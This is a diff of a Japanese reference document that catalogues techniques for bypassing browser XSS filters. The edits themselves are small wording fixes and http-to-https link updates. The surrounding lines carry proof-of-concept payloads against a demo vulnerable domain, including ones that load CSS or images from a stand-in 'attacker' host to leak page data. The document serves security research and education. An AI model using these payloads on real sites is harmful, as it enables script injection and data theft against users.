@@ -151,7 +151,7 @@ https://vulnerabledoma.in/bypass/text?type=8&q=%3Cimg%20src=%22https://attacker/
 
 参考URL:
 * http://www.businessinfo.co.uk/labs/talk/The_Sexy_Assassin.ppt
-* http://masatokinugawa.l0.cm/2015/10/css-based-attack-abusing-unicode-range.html
+* https://masatokinugawa.l0.cm/2015/10/css-based-attack-abusing-unicode-range.html
 
 https://vulnerabledoma.in/bypass/text?q=%3Cstyle%3E@import%20%27//attacker/test.css%27%3C/style%3E
 ```html
@@ -165,7 +165,7 @@ https://vulnerabledoma.in/bypass/text?q=%3Clink%20rel=stylesheet%20href=//attack
 
 ### SVGアニメーションのvalues属性の利用(Safariのみ)
 攻撃可能条件:
-1. 任意のタグが書けるXSSがある
+1. 任意のタグを書けるXSSがある
 
 参考URL:
 * https://bugs.chromium.org/p/chromium/issues/detail?id=709365
@@ -179,7 +179,7 @@ https://vulnerabledoma.in/bypass/text?q=%3Csvg%20xmlns:xlink=http://www.w3.org/1
 ```
 ### 複数のnull文字の利用(Safariのみ)
 攻撃可能条件:
-1. 任意のタグが書けるXSSがある
+1. 任意のタグを書けるXSSがある
 2. nullバイトが出力される
 3. 直前に空白文字がない
 
@@ -194,7 +194,7 @@ https://vulnerabledoma.in/bypass/text?q=%00%00%00%00%00%00%00%3Cscript%3Ealert(1
 ```
 ### scriptタグ内の`-->`によるコメントの利用(Safariのみ)
 攻撃可能条件:
-1. 任意のタグが書けるXSSがある
+1. 任意のタグを書けるXSSがある
 2. 後続に改行をはさまずscriptタグの閉じタグがある
 
 参考URL:
@@ -211,12 +211,12 @@ https://vulnerabledoma.in/bypass/text?type=9&q=%3Cscript%3Ealert(1)%0A--%3E
 
 #### Flashの利用
 攻撃可能条件:
-1. 任意のタグが書けるXSSがある
+1. 任意のタグを書けるXSSがある
 2. 直後に空白文字がこないか、それ以降に`'"`がある
 3. ターゲットの環境でFlashが利用できる
 
 参考URL:
-* http://masatokinugawa.l0.cm/2016/05/xss8.html
+* https://masatokinugawa.l0.cm/2016/05/xss8.html
 
 PoC:
 
@@ -231,7 +231,7 @@ PoC:
 
 #### 相対URLでロードしているスクリプトの利用
 攻撃可能条件:
-1. 任意のタグが書けるXSSがある
+1. 任意のタグを書けるXSSがある
 2. 直後に空白文字がこないか、それ以降に`'"`がある
 3. それ以降に相対URLでスクリプトをロードしている部分がある
 
@@ -244,7 +244,7 @@ https://vulnerabledoma.in/bypass/text?type=9&q=%3Cbase%20href=//cors.l0.cm/
 
 ### ISO-2022-JPのエスケープシーケンスの利用
 攻撃可能条件: 
-1. 任意のタグが書けるXSSがある
+1. 任意のタグを書けるXSSがある
 2. ページに文字コード指定がない
 
 補足:
@@ -275,7 +275,7 @@ XSS Auditorはクエリを持たない同一ドメインのリソースのロー
 
 #### パスにXSSがあるケース(Chromeのみ)
 攻撃可能条件: 
-1. 任意のタグが書けるXSSがパスにある
+1. 任意のタグを書けるXSSがパスにある
 2. そのページの表示にクエリを必要としない
 
 PoC:
@@ -286,7 +286,7 @@ PATH_INFO:/<link rel=import href="/bypass/path/<script>alert(1)</script>">
 ```
 #### ファイルのアップロード機能
 攻撃可能条件: 
-1. 任意のタグが書けるXSSがある
+1. 任意のタグを書けるXSSがある
 2. 同じオリジンにユーザーがアップロードしたファイルをホストしている
 
 PoC:
@@ -302,7 +302,7 @@ https://vulnerabledoma.in/bypass/text?q=%3Clink%20rel=import%20href=/bypass/user
 ```
 #### Flashと`flashvars`の利用
 攻撃可能条件: 
-1. 任意のタグが書けるXSSがある
+1. 任意のタグを書けるXSSがある
 2. 同じオリジンに`ExnternalInterface.call()`にパラメータ文字列を未エスケープで渡しているFlashがある
 3. ターゲットの環境でFlashが利用できる
 
@@ -322,7 +322,7 @@ ExternalInterface.call("setTimeout", ExternalInterface.objectID + '_event' + "('
 ```
 #### Flashの`ExternalInterface.objectID`と`ExternalInterface.call()`の利用
 攻撃可能条件: 
-1. 任意のタグが書けるXSSがある
+1. 任意のタグを書けるXSSがある
 2. 同じオリジンに`ExternalInterface.objectID`が`ExternalInterface.call()`に渡されているFlashがある
 3. ターゲットの環境でFlashが利用できる
 
@@ -342,7 +342,7 @@ ExternalInterface.call(ExternalInterface.objectID + '_init');
 ```
 #### Angularの利用
 攻撃可能条件: 
-1. 任意のタグが書けるXSSがある
+1. 任意のタグを書けるXSSがある
 2. 同じオリジン上に、Angularをホストしているか、CORSに対応したCDNからAngularをロードしているページがある
 
 補足:
@@ -350,7 +350,7 @@ ExternalInterface.call(ExternalInterface.objectID + '_init');
 Angularはng-appという属性を持つタグ内で{{}}で囲まれたテンプレートを展開しようとする。テンプレートはスクリプトを実行できる。
 
 参考URL:
-* http://blog.portswigger.net/2016/01/xss-without-html-client-side-template.html
+* https://blog.portswigger.net/2016/01/xss-without-html-client-side-template.html
 
 PoC:
 
@@ -367,7 +367,7 @@ https://vulnerabledoma.in/bypass/text?q=%3Cscript%20src=%22/js/angular1.6.4.min.
 ```
 #### Vue.jsの利用
 攻撃可能条件: 
-1. 任意のタグが書けるXSSがある
+1. 任意のタグを書けるXSSがある
 2. 同じオリジン上に、Vue.jsをホストしているか、CORSに対応したCDNからロードしているページがある
 3. 細工したタグに対してテンプレートの展開を実行できるスクリプトがそのページまたは同じオリジン上に存在する
 
@@ -379,7 +379,7 @@ PoC:
 ```
 #### jQueryの利用
 攻撃可能条件: 
-1. 任意のタグが書けるXSSがある
+1. 任意のタグを書けるXSSがある
 2. 同じオリジン上に、jQueryをホストしているか、CORSに対応したCDNからjQueryをロードしているページがある
 3. 細工したformタグに対してjQueryの追加系関数を実行できるスクリプトがそのページまたは同じオリジン上に存在する
 
@@ -420,7 +420,7 @@ $(document).ready(function(){
 ```
 #### underscore.jsの利用
 攻撃可能条件:
-1. 任意のタグが書けるXSSがある
+1. 任意のタグを書けるXSSがある
 2. 同じオリジン上に、underscore.jsをホストしているか、CORSに対応したCDNからロードしているページがある
 3. 細工したscriptタグに対してテンプレートの展開を実行できるスクリプトがそのページまたは同じオリジン上に存在する
 
@@ -432,7 +432,7 @@ PoC:
 ```
 #### JSXTransformer/babel-standaloneなどのJSX変換スクリプトの利用
 攻撃可能条件: 
-1. 任意のタグが書けるXSSがある
+1. 任意のタグを書けるXSSがある
 2. 同じオリジン上に、JSXTransformer.jsなどのJSX変換スクリプトをホストしているか、CORSに対応したCDNからそれらをロードしているページがある
 
 補足:
@@ -449,7 +449,7 @@ alert(1)//--></svg><script>0</script>
 ### `document.write()`時に半端なタグを利用する(Chromeのみ)
 攻撃可能条件:
 1. URLを`document.write()`するXSSがある
-2. `document.write()`する後ろに別のHTMLタグがある(以下のPoCの場合、`</body>`がこのタグに該当)
+2. 攻撃に使用するタグを `document.write()` の外で閉じることができる(以下のPoCの場合、`</body>`を閉じタグに利用)
 
 参考URL:
 * https://bugs.chromium.org/p/chromium/issues/detail?id=421786
@@ -467,7 +467,7 @@ document.write(decodeURIComponent(hash));
 ```
 ### 半端なformタグの利用(情報の取得のみ)(Safariのみ)
 攻撃可能条件:
-1. 任意のタグが書けるXSSがある
+1. 任意のタグを書けるXSSがある
 2. 秘密情報を含む既存のフォーム内容の送信先になれる位置に新たなformタグを置ける
 
 参考URL:
@@ -575,7 +575,7 @@ https://vulnerabledoma.in/bypass/text?type=8&q=%3Cimg%20src=%22https://attacker/
 
 ### XML namespaceに偽装した文字列の利用(Edgeのみ)
 攻撃可能条件: 
-1. 任意のタグが書けるXSSがある
+1. 任意のタグを書けるXSSがある
 2. ターゲットの環境でFlashが有効になっている
 3. `X-XSS-Protection:1; mode-block`ヘッダがついていない
 
@@ -584,7 +584,7 @@ https://vulnerabledoma.in/bypass/text?type=8&q=%3Cimg%20src=%22https://attacker/
 EdgeはXML namespaceが付いたタグも遮断しようとする。`<embed/:script`といった文字列を普通のHTML中で使うと、本来はembedタグと解釈されるべきところを、scriptタグと解釈し、遮断に失敗する。遮断動作は起きたことになるため、`X-XSS-Protection:1; mode-block`ヘッダがついているとバイパスに失敗する。
 
 参考URL:
-* http://masatokinugawa.l0.cm/2016/12/xss9.html
+* https://masatokinugawa.l0.cm/2016/12/xss9.html
 
 PoC:
 
@@ -595,11 +595,11 @@ https://vulnerabledoma.in/bypass/text?q=%3Cembed/:script%20allowscriptaccess=alw
 
 ### HZ-GB-2312のエスケープシーケンスの利用
 攻撃可能条件:
-1. 任意のタグが書けるXSSがある
+1. 任意のタグを書けるXSSがある
 2. `Content-Type`ヘッダで文字コード指定がない
 
 参考URL:
-* http://masatokinugawa.l0.cm/2015/09/xss7.html
+* https://masatokinugawa.l0.cm/2015/09/xss7.html
 
 PoC:
 
@@ -620,7 +620,7 @@ IE/Edgeはナビゲーション時、ナビゲーション前のページの文�
 以下のPoCで使用するx-chinese-cnsという文字コードで具体例を示す。x-chinese-cnsでは`旡`という文字が0xA13Eにマップされている。このとき、ページの文字コードとしてx-chinese-cnsが設定されたページからこの文字列を含むクエリ`<script/旡`を反射型XSSを持つパラメータにつけて送信する。すると、送信されるリクエストは、`旡`をUTF-8で表現したものではなく、x-chinese-cnsでエンコードしたバイトそのものである`</script/0xA1>` (0x3Eは`>`)となり、ページ中には`<script>`タグが書き込まれる。通常なら`<script>`タグを書けばXSSフィルターは動作するはずだが、ここでは動作しない。この理由は、フィルターは誤って`<script/旡`という文字列をみており、遮断条件`<sc{r}ipt.*?>`にマッチしなかったためであると推測される。
 
 参考URL:
-* http://masatokinugawa.l0.cm/2017/05/xss14.html
+* https://masatokinugawa.l0.cm/2017/05/xss14.html
 
 PoC:
 
@@ -657,7 +657,7 @@ PoC:
 2. ターゲットがAdobe Acrobat Readerプラグインを使用している
 
 参考URL:
-* http://insert-script.blogspot.com/2017/01/complete-internet-explorer-xss-filter.html
+* https://insert-script.blogspot.com/2017/01/complete-internet-explorer-xss-filter.html
 
 PoC:
 
@@ -757,7 +757,7 @@ trailer
 
 ### XMLへのContent Sniffingの利用(IEのみ)
 攻撃可能条件:
-1. 任意のタグが書けるXSSがある
+1. 任意のタグを書けるXSSがある
 2. `X-Content-Type-Options:nosniff`がついていない
 3. ページの先頭から文字列を記述できる
 
@@ -806,7 +806,7 @@ function go(){
 3. そのページのドキュメントモードが9以下に設定されているか、フレームに埋め込むなどで9以下のドキュメントモードを設定できる
 
 参考URL:
-* http://masatokinugawa.l0.cm/2017/05/xss13.html
+* https://masatokinugawa.l0.cm/2017/05/xss13.html
 
 PoC:
 
@@ -870,7 +870,7 @@ https://vulnerabledoma.in/bypass/form?q=%26%23x22%3B%3E%26%23x3C%3Bscript%3Ealer
 
 #### optionタグの利用
 攻撃可能条件:
-1. 任意のタグが書けるXSSがある
+1. 任意のタグを書けるXSSがある
 2. そのXSSが既存のフォーム内にある
 
 参考URL:
@@ -886,7 +886,7 @@ https://vulnerabledoma.in/bypass/form3?q=%3Cbutton%20formaction=form3%3ECLICK%3C
 ```
 #### 空のiframeの利用
 攻撃可能条件:
-1. 任意のタグが書けるXSSがある
+1. 任意のタグを書けるXSSがある
 2. そのページがフレームへの埋め込みを許可している
 
 補足:
